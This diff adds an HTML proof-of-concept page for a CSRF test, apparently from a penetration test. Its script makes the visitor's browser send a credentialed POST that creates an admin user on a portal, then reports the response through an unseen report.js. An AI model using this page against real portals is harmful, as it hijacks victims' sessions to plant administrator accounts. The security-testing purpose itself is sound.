@@ -1,0 +1,16 @@
+<!DOCTYPE html>
+<title>CSRF test (fetch)</title>
+<p>CSRF test: a script posts JSON to the portal, as you.</p>
+<script src="report.js"></script>
+<script>
+(async () => {
+  const r = await fetch(PORTAL + "/api/company/users", {
+    method: "POST", credentials: "include",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ name: "CSRF Fetch", role: "admin",
+                           email: "csrf.fetch@pentest-b.example" }) });
+  const body = await r.json();
+  await report({ from: location.host, status: r.status,
+                 answer: JSON.stringify(body) });
+})().catch((e) => report({ from: location.host, error: String(e) }));
+</script>
